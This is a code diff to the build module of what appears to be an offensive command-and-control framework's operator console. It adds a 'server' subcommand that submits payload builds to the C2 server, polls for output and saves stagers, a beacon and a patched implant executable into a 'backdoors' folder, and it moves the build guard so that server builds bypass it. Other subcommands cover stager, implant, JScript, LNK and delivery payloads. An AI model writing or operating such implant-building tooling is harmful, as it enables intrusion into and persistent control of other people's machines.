@@ -1,6 +1,7 @@
 """BuildMixin — payload build, generate, and module reload commands."""
 
 import sys
+import time
 from pathlib import Path
 
 # ── Builder (bab package) ──────────────────────────────────────────────────────
@@ -67,10 +68,16 @@ class BuildMixin:
     # ── build ─────────────────────────────────────────────────────────────────
 
     def do_build(self, arg):
-        """build [config|all|stager|implant|jscript|lnk|zip|deliver|encrypt]  —  Payload builder"""
-        if not self._build_guard(): return
+        """build [config|all|stager|implant|jscript|lnk|zip|deliver|encrypt|server]  —  Payload builder"""
         parts = arg.strip().split()
         sub   = parts[0].lower() if parts else ""
+
+        # Server-side build — no local Rust/builder required
+        if sub == "server":
+            self._do_build_server(parts[1:])
+            return
+
+        if not self._build_guard(): return
         dispatch = {
             "config":   self._do_build_config,
             "all":      self._do_build_all,
@@ -91,7 +98,7 @@ class BuildMixin:
     def _do_build_status(self):
         cfg  = self._build_cfg()
         show_build_cfg(cfg)
-        subs = "config · all · stager · implant · jscript · lnk · zip · deliver · encrypt"
+        subs = "config · all · stager · implant · jscript · lnk · zip · deliver · encrypt · server"
         print(f"  {bold('Subcommands:')}  {grey(subs)}\n")
 
     def _do_build_config(self):
@@ -166,8 +173,71 @@ class BuildMixin:
         output_path = Path(args[1]).expanduser() if len(args) > 1 else input_path.with_suffix(".enc")
         encrypt_shellcode_file(input_path, output_path, self._build_cfg())
 
+    def _do_build_server(self, parts):
+        """Submit a build to the C2 server and stream output as it runs."""
+        build_type = parts[0] if parts else "all"
+        if build_type not in ("all", "stager", "implant"):
+            err("Usage: build server [all|stager|implant]")
+            return
+        s, url = self._session()
+        if not s: return
+
+        cfg = self._build_cfg()
+        info(f"Submitting {cyan(build_type)} build to server  {grey(url)}")
+        resp = check(s.post(f"{url}/api/build", json={"type": build_type, "config": cfg}))
+        if not resp: return
+        try:
+            job_id = resp.json()["job_id"]
+        except Exception:
+            err(f"Unexpected response: {resp.text[:200]}")
+            return
+        info(f"Job  {cyan(job_id)}")
+        print()
+
+        seen = 0
+        while True:
+            time.sleep(2)
+            r = check(s.get(f"{url}/api/build/{job_id}"))
+            if not r: return
+            try:
+                data = r.json()
+            except Exception:
+                err("Unexpected poll response")
+                return
+            lines = data.get("lines", [])
+            for line in lines[seen:]:
+                print(f"  {grey(line)}")
+            seen = len(lines)
+            status = data.get("status", "running")
+            if status != "running":
+                break
+
+        print()
+        if status == "done":
+            ok("Build completed")
+            out_dir = Path(__file__).parent.parent / "backdoors"
+            for art in data.get("artifacts", []):
+                self._download_artifact(s, url, job_id, art["name"], out_dir)
+        else:
+            err("Build failed on server")
+
+    def _download_artifact(self, s, url, job_id, filename, out_dir):
+        r = s.get(f"{url}/api/build/{job_id}/artifact/{filename}")
+        if not r.ok:
+            err(f"Download failed: {filename}  HTTP {r.status_code}")
+            return
+        if "stager" in filename:
+            dest = out_dir / "stagers" / filename
+        elif filename in ("beacon.bin", "implant_patched.exe"):
+            dest = out_dir / "implant" / filename
+        else:
+            dest = out_dir / filename
+        dest.parent.mkdir(parents=True, exist_ok=True)
+        dest.write_bytes(r.content)
+        ok(f"  {dest.relative_to(out_dir.parent)}  ({len(r.content):,} bytes)")
+
     def complete_build(self, text, line, begidx, endidx):
-        subs = ["config", "all", "stager", "implant", "jscript", "lnk", "zip", "deliver", "encrypt"]
+        subs = ["config", "all", "stager", "implant", "jscript", "lnk", "zip", "deliver", "encrypt", "server"]
         if any(s in line for s in ["encrypt"]):
             return self._path_complete(text, line, begidx)
         return [s for s in subs if s.startswith(text)]
